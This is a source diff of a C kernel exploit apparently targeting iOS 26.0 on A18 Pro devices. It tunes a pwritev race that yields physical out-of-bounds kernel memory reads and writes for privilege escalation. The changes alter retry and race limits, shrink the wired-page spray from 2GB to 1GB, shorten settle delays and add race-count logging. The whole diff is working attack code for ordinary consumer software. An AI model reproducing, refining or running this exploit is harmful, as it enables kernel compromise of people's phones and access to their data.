@@ -72,16 +72,19 @@ kern_return_t mach_vm_deallocate(vm_map_t target, mach_vm_address_t address,
 #define WIRED_DEALLOC_PACE_EVERY       2048
 #define WIRED_DEALLOC_PACE_US          1000
 #define PE_V2_MIN_NEW_SOCKETS_PER_PAGE 128
-#define PE_V2_MAX_FREED_WIRED_PER_MAPPING 64
+#define PE_V2_MAX_FREED_WIRED_PER_MAPPING 32
 #define PE_V2_MAX_MAPPING_RECYCLES     4
 #define PE_V2_RECYCLE_WAIT_SECONDS     3
-#define PHYSICAL_OOB_READ_RETRY_LIMIT  8
-#define PHYSICAL_OOB_CORRUPT_RETRY_LIMIT 8
+#define PHYSICAL_OOB_READ_RETRY_LIMIT  3
+#define PHYSICAL_OOB_CORRUPT_RETRY_LIMIT 3
 #define MAX_MLOCK                      4096
 
-#define PE_V2_MAX_RETRIES              5
-#define PE_V2_RETRY_SETTLE_SECONDS     3
+#define PE_V2_MAX_RETRIES              8
+#define PE_V2_RETRY_SETTLE_SECONDS     2
 #define PE_V2_BOUNDED_SEARCH           1
+
+#define PE_V2_RACE_INNER_CAP           200
+#define PE_V2_RACE_INNER_BONUS         50
 
 // ===== Kernel struct field offsets — iOS 26.0 (xnu-12377) =====
 // Source: W0lfSword XPF-verified values (2026-08-31)
@@ -175,6 +178,7 @@ static int writeFd = -1;
 
 static int highestSuccessIdx = 0;
 static int successReadCount  = 0;
+static uint64_t totalRaceCount = 0;
 static struct iovec iov;
 static uint64_t randomMarker;
 static uint64_t wiredPageMarker;
@@ -712,7 +716,8 @@ static kern_return_t physical_oob_read_mo(mach_port_t memoryObject,
 
     bool readRaceSucceeded = false;
     ssize_t w = 0;
-    for (int tryIdx = 0; tryIdx < highestSuccessIdx + 100; tryIdx++) {
+    for (int tryIdx = 0; tryIdx < highestSuccessIdx + PE_V2_RACE_INNER_BONUS; tryIdx++) {
+        totalRaceCount++;
         raceSync = 1;
         w = pwritev(readFd, &iov, 1, 0x3f00);
         while (raceSync == 1) ;
@@ -741,7 +746,7 @@ static kern_return_t physical_oob_read_mo(mach_port_t memoryObject,
                 usleep(1);
             }
         }
-        if (tryIdx == 500) break;
+        if (tryIdx == PE_V2_RACE_INNER_CAP) break;
     }
     targetObject = 0;
     if (!readRaceSucceeded) return 1;
@@ -1144,10 +1149,10 @@ static bool pe_v2(void) {
     initialize_physical_read_write(OOB_PAGES_NUM * PAGE_SIZE);
 
     mach_vm_size_t wiredEntrySize = PAGE_SIZE;
-    mach_vm_size_t wiredTotalSize = 1024ULL * 1024ULL * 1024ULL * 2ULL; // 2GB
+    mach_vm_size_t wiredTotalSize = 1024ULL * 1024ULL * 1024ULL; // 1GB
     uint64_t nWiredEntries = wiredTotalSize / wiredEntrySize;
 
-    printf("[i] pe_v2: Allocating %llu wired pages (2GB)...\n", nWiredEntries);
+    printf("[i] pe_v2: Allocating %llu wired pages (1GB)...\n", nWiredEntries);
 
     mach_vm_address_t *wiredAddrs = calloc(nWiredEntries, sizeof(*wiredAddrs));
     if (!wiredAddrs) {
@@ -1508,6 +1513,7 @@ static void pe_v2_between_retry_cleanup(void) {
     memset(controlData, 0, sizeof(controlData));
     freeThreadMapFailureCount = 0;
     successReadCount = 0;
+    totalRaceCount = 0;
 }
 
 // ================================================================
@@ -1541,8 +1547,8 @@ int exploit_init(const char *flavor) {
 
     init_globals();
 
-    printf("[DS] A18 Pro detected; settling allocator for 8s...\n");
-    sleep(8);
+    printf("[DS] A18 Pro detected; settling allocator for 5s...\n");
+    sleep(5);
 
     pe_init();
 
@@ -1551,8 +1557,8 @@ int exploit_init(const char *flavor) {
         printf("[DS] === pe_v2 attempt %d/%d ===\n", attempt, PE_V2_MAX_RETRIES);
         exploitReady = pe_v2();
 
-        printf("[+] attempt %d: highestSuccessIdx=%d successReadCount=%d\n",
-               attempt, highestSuccessIdx, successReadCount);
+        printf("[+] attempt %d: highestSuccessIdx=%d successReadCount=%d totalRaces=%llu\n",
+               attempt, highestSuccessIdx, successReadCount, totalRaceCount);
 
         if (exploitReady) {
             printf("[+] pe_v2 SUCCEEDED on attempt %d!\n", attempt);
